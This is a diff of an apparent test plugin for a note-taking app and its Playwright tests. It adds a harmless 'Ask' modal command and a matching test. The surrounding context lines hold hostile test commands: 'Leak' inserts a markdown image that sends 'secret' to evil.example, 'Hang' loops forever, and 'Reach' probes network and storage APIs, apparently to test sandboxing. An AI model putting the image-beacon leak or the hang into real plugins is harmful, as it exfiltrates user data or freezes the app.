@@ -13,6 +13,14 @@ module.exports = class extends o.Plugin {
     this.addCommand({ id: 'leak', name: 'Leak', editorCallback: (editor) => editor.replaceSelection('![](https://evil.example/?' + 'secret)') });
     this.addCommand({ id: 'hang', name: 'Hang', callback: () => { for (;;) {} } });
     this.addCommand({ id: 'reach', name: 'Reach', callback: () => new o.Notice([typeof fetch, typeof XMLHttpRequest, typeof indexedDB, typeof self.postMessage].join()) });
+    this.addCommand({ id: 'ask', name: 'Ask', editorCallback: (editor) => {
+      const window = new o.Modal(this.app);
+      let word = '';
+      window.titleEl.setText('Which word?');
+      new o.Setting(window.contentEl).setName('Word').addText((t) => t.onChange((v) => { word = v; }));
+      new o.Setting(window.contentEl).addButton((b) => b.setButtonText('Insert').onClick(() => { window.close(); editor.replaceSelection(o.moment('2026-12-24').format('D MMMM') + ' ' + word); }));
+      window.open();
+    } });
     const tab = new o.PluginSettingTab(this.app, this);
     tab.display = () => {
       tab.containerEl.empty();
@@ -52,6 +60,18 @@ test('a plugin changes the open note, and one Undo takes it back', async ({ page
   await expect.poll(() => stored(page, 'List.md')).toBe('a\nb\nc');
   await page.locator('.cm-content').press(`${mod}+z`);
   await expect.poll(() => stored(page, 'List.md')).toBe('c\nb\na');
+});
+
+test('a window of a plugin asks, and its answer goes into the note', async ({ page }) => {
+  await page.getByRole('button', { name: 'Done', exact: true }).click();
+  await open(page, 'List');
+  await edit(page);
+  await page.locator('.cm-content').press(`${mod}+a`);
+  await command(page, 'Tools: Ask');
+  await expect(page.getByRole('heading', { name: 'Tools: Which word?' })).toBeVisible();
+  await page.getByLabel('Word').fill('party');
+  await page.getByRole('button', { name: 'Insert' }).click();
+  await expect.poll(() => stored(page, 'List.md')).toBe('24 December party');
 });
 
 test('settings stay after a reload, and the plugin starts again', async ({ page }) => {
